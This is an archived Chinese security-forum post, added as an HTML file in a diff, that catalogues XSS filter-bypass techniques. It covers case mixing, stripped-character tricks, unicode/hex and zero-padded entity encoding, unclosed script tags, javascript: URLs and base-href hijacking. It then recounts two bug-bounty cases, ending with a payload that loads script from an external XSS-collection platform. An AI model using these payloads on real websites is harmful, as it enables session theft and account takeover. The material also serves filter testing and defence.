@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>记录几种XSS绕过方式</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>记录几种XSS绕过方式</h1>
+
+<div class="meta">
+
+作者：陈祝0ne
+
+<br>
+
+发布时间：2020-03-26 14:44:48
+
+<br>
+
+浏览：8044
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">记录几种XSS绕过方式</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-03-26 14:44:48</span>
+<span class="meta_comments"><a href="articles-55587.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-13397.html" title="陈祝0ne" rel="author" class="article-meta-data"><i class="fa fa-user"></i>陈祝0ne</a></span>
+                        <span class="meta_eyes">8044</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5">前言：第一次发文章 不会排版 本人原本是靠签到存活的</font></strong><strong><font size="5"> 后来有一天忘记签到..........</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5"><br>
+</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5">一.服务端全局替换为空的特性</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><br>
+</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"> 比如某站正则 过滤了onerror 过滤了script 这些&nbsp;&nbsp;但是“ 或者 ‘ 这这种符号会变成空可以绕过</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><br>
+</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"> 例如代码</font></p><div id="code0"><pre><font style="font-size: 12px"><code class="javascript">&lt;img src=1 oner”ror=alert(1)&gt;</code></font></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><br>
+</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"> 利用 某字符转换为空 来绕过&nbsp;&nbsp;我下面写了个</font><font size="3">挖掘案例</font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#262626"><strong><font size="5">二.大小写绕过</font></strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">比如正则过滤了onerror script 这些 没有设置大小写 </p><p style="line-height: 30px; text-indent: 2em; text-align: left;">&nbsp; &nbsp;&nbsp;&nbsp;绕过 payload</p><div id="code3"><pre><code>&lt;ScRiPt&gt;alert(1)&lt;/ScRipt&gt;</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code4"><pre><code>&lt;img src=1 ONeRror=alert(1)&gt;</code></pre></div><p></p><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5">二.进制代替</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="1">在json这种包里</font></p><div class="wp-caption aligncenter"><font size="1"><a href="https://www.t00ls.com/attachments/month_2003/200326155679ac9432e70730b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200326155679ac9432e70730b5.png" class="size-full visible animated" width="480px"></a></font></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2">可以用\u003c 代替&lt;&nbsp; &nbsp; 用\u003e 代替 &gt; </font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2">还可以用\x3c 代替&nbsp;&nbsp;&lt;&nbsp;&nbsp;用\x3e&nbsp;&nbsp;代替&gt;</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"><strong>下面写了个挖掘某src的案例</strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5">三.自动闭合</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2">比如&lt;script&gt;alert(1)&lt;/script&gt;会被检测&nbsp;&nbsp;但是你不闭合就行了</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2">&lt;script&gt;alert(1)&lt;/script 就没事</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="5">四.伪协议</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="3">实战日管理员难顶，但是你提交src的话 还是会收的</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">他过滤了on函数这些 肯定用不了 但是可以用伪协议</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code5"><pre><code>&lt;a href="javascript:alert(1)"&gt;1&lt;/a&gt;</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code6"><pre><code>&lt;iframe src="javascript:alert(1)"&gt;</code></pre></div><p></p><br>
+<br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><strong>五.编码绕过</strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="2">这里了是过滤了 alert prompt 这些弹窗 有时候我提交 console.log(1)&nbsp;&nbsp;但是审核会让你证明能弹窗&nbsp;&nbsp;</font></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"><strong>我们通过事件来执行弹窗&nbsp;&nbsp;过滤了说的那些弹窗 就可以用编码 </strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"><strong>像alert&nbsp;&nbsp;prompt这些 可以替换为&nbsp; &nbsp; hex 编码 demical编码 unicode 编码 html实体编码</strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"><strong>像alert 后面的（）括号 可以替换为&nbsp; &nbsp;hex 编码 demical 和html 实体 实体编码</strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong>举个例子将a 实体化 </strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003261601eb5cc65a441a12c4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261601eb5cc65a441a12c4.png" class="size-full visible animated" width="375px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="2"><strong>alert 可以变成 </strong></font><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em">alert(1) </font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em">对了 在&lt;a href=""&gt;里面就可以在双引号里面用实体编码 这样有时候直接绕过JavaScript的限制</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em"></font></font></font></p><div id="code1"><pre><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em"><code class="javascript">&lt;a href="javasript:alert(1)"&gt;</code></font></font></font></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em"><br>
+</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em"><br>
+</font></font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 1.1em">&nbsp; &nbsp;&nbsp; &nbsp;这里讲一下B哥教的操作在X后面加很多个0 就能绕过 亲测绕过比如 a 原来的实体编码是 </font></font></font></p><div id="code7"><pre><code>&amp;#x61;</code></pre></div><font color="#111111"><font face="微软雅黑 "><font style="font-size: 15.4px">&nbsp;&nbsp;然后加了很多个0 变为</font></font></font><div id="code8"><pre><code>&amp;#x0000000061;</code></pre></div><font style="font-size: 12px"><font color="#111111"><font face="微软雅黑 "><font style="font-size: 15.4px">&nbsp;&nbsp;ps：什么？绕不过，多加几个0试试</font></font></font></font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5"><strong>六.规定资源</strong></font></p><strong><font size="3">&nbsp; &nbsp; </font></strong><br>
+<strong><font size="3">&nbsp; &nbsp;&nbsp;&nbsp;这时候 过滤了on 函数 过滤 script 这些 还是有机会的</font></strong><font size="3"></font><strong><font size="3">这个还是有点骚气 比如某网站前端加载了1.js 文件</font></strong><font size="3"></font><strong><font size="3">&nbsp; &nbsp;&nbsp;&nbsp;<br>
+</font></strong><p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><font size="3"></font></strong></p><div id="code2"><pre><code class="javascript">&nbsp; &nbsp;&nbsp;&nbsp;&lt;base href="http://www.test.com"&gt;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003261549ae18bbe1c8513b2e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261549ae18bbe1c8513b2e.png" class="size-full visible animated" width="234px"></a></div><br>
+<br>
+<font color="#595959"><font face="SFMono-Regular, Consolas, ">&nbsp; &nbsp;&nbsp;&nbsp;用上面这个代码&nbsp;&nbsp;这个能规定这个加载哪个地方的js</font></font><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px"><br>
+</font></font></font><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px">&nbsp; &nbsp;所以上面加载的js就会加载<a href="https://www.t00ls.com/" target="_blank">www.test.com</a>的js</font></font></font><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px"><br>
+</font></font></font><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px">&nbsp; &nbsp;所以实战就很简单 我们用自己的网站 上面放个js文件 </font></font></font><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px">&nbsp; &nbsp;里面内容为alert(1)</font></font></font><font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px">&nbsp; &nbsp; <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/200326160022cdcea2f78c04dd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200326160022cdcea2f78c04dd.png" class="size-full visible animated" width="442px"></a></div><br>
+</font></font></font><font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><br>
+</font></font><font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><font style="font-size: 13px">&nbsp; &nbsp;用这个代码 让他加载我们网站的js文件</font></font></font><br>
+<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003261550cbb36895fd1d1636.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261550cbb36895fd1d1636.png" class="size-full visible animated" width="427px"></a></div><br>
+<font face="SFMono-Regular, Consolas, Liberation Mono, Menlo, Courier, monospace "><font color="#595959"><br>
+</font></font><br>
+<br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font size="5">挖掘某厂商案例一</font><font style="font-size: 12px"><strong>（根据转换某字符为空）</strong></font></p><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">我直接插入&lt;img src=1 onerror=alert(1)&gt;</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">发现失败 </font></p><div class="wp-caption aligncenter"><font style="font-size: 12px"><a href="https://www.t00ls.com/attachments/month_2003/2003261556dc1cdb5eedf5c074.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261556dc1cdb5eedf5c074.png" class="size-full visible animated" width="450px"></a></font></div><font style="font-size: 12px"> 然会一个一个代码删减 删到 </font><font style="font-size: 12px"><font color="#262626">&lt;img src=1 onerro&gt; 发现可以了 他就是正则过滤了onerror 而没有直接过滤on</font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">重新输入&lt;"&gt; &lt;?&gt; &lt;/&gt; &lt;'&gt; &lt;\&gt;</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">到了&lt;\&gt; 这里 发现里面替换成空了</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"> 然后利用这个特性 构造payload </font><font style="font-size: 12px">在onerror里面加个\</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code9"><pre><code>&lt;img src=1 onerr\or=alert&amp;#x28;1&amp;#x29;&gt;</code></pre></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#262626">这样就绕过了正则 后面是编码代替括号 因为过滤了括号</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#262626">然后就可以了</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032615565a12d14b0c9fe0d7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032615565a12d14b0c9fe0d7.png" class="size-full visible animated" width="427px"></a></div><br>
+<p></p><br>
+<br>
+<br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><strong><strong><font size="5">挖掘某厂商案例二（利用\u003c 大小写&nbsp;&nbsp;自动闭合绕过）</font></strong></strong></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">&nbsp; &nbsp;&nbsp; &nbsp; 这里插入payload：</font></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/200326155679ac9432e70730b5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200326155679ac9432e70730b5.png" class="size-full visible animated" width="480px"></a></div><font style="font-size: 12px"><div id="code10"><pre><code>&lt;img src=1 onerror=alert(1)&gt;</code></pre></div></font><font style="font-size: 12px">会被过滤</font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"></font></p><div class="wp-caption aligncenter"><font style="font-size: 12px"><a href="https://www.t00ls.com/attachments/month_2003/200326164110d9884ddea3b93c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200326164110d9884ddea3b93c.png" class="size-full visible animated" width="299px"></a></font></div><font style="font-size: 12px"><br>
+</font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">然后用\u003img/src=1\u003e (&lt;img src=1&gt;)</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">发现&nbsp;&nbsp;内容都变空了 </p><p style="line-height: 30px; text-indent: 2em; text-align: left;">将末尾的\u003e换成原来的&gt;&nbsp;&nbsp;发现内容还是会空</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032616431bdd40385b6134dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032616431bdd40385b6134dc.png" class="size-full visible animated" width="128px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font face="微软雅黑, sans-serif "><font style="font-size: 12px">用</font></font><font style="font-size: 12px"> \u003c&nbsp;&nbsp;</font><font face="微软雅黑, sans-serif "><font style="font-size: 12px">来代替</font></font><font style="font-size: 12px">&lt;&nbsp;&nbsp;</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><br>
+</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">后面只用了\u00c 后面不加闭合&nbsp; &nbsp;但是过滤了onerror 函数 还是会把所有内容变为空 &lt;div&gt;空内容&lt;/div&gt;</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032616431bdd40385b6134dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032616431bdd40385b6134dc.png" class="size-full visible animated" width="128px"></a></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">然后试用script&nbsp;&nbsp;来加载js&nbsp;&nbsp;服务端会返回500</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"></font></p><div class="wp-caption aligncenter"><font style="font-size: 12px"><a href="https://www.t00ls.com/attachments/month_2003/200326164639f580353829c904.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200326164639f580353829c904.png" class="size-full visible animated" width="187px"></a></font></div><font style="font-size: 12px"><br>
+</font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">他这里出现这两个 \u003c&nbsp; &nbsp;\u003e 会被检测 \x3c 也是</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">然后script 出现也会被检测</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">直接尝试大小写 绕过</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">script 改为SCriPT</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><strong></strong></font></p><div class="wp-caption aligncenter"><font style="font-size: 12px"><strong><a href="https://www.t00ls.com/attachments/month_2003/2003261559283600e6ff0d7bc9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261559283600e6ff0d7bc9.png" class="size-full visible animated" width="183px"></a></strong></font></div><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">利用了大小写 绕过</font><font style="font-size: 12px">然后后面发现可以自动闭合&nbsp; &nbsp;</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">我们知道&lt;script src=11111&gt; 这里不用闭合&lt;/script&gt; 也能加载js文件&nbsp;&nbsp;/代替下空格</font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">最后payload为:<strong>\u003cScRiPt/src=xss平台地址?</strong></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px"><strong></strong></font></p><div class="wp-caption aligncenter"><font style="font-size: 12px"><strong><a href="https://www.t00ls.com/attachments/month_2003/2003261559283600e6ff0d7bc9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003261559283600e6ff0d7bc9.png" class="size-full visible animated" width="183px"></a></strong></font></div><font style="font-size: 12px"><strong><br>
+</strong></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font style="font-size: 12px">我在xss地址后面加了个问号 因为输出的内容里有个乱七八糟在里面 然后问号直接给他过滤掉 只加载前面的内容</font></p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/33/97_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13397.html"><span>陈祝0ne</span></a><span class="posts">10篇文章</span><span class="posts">67篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
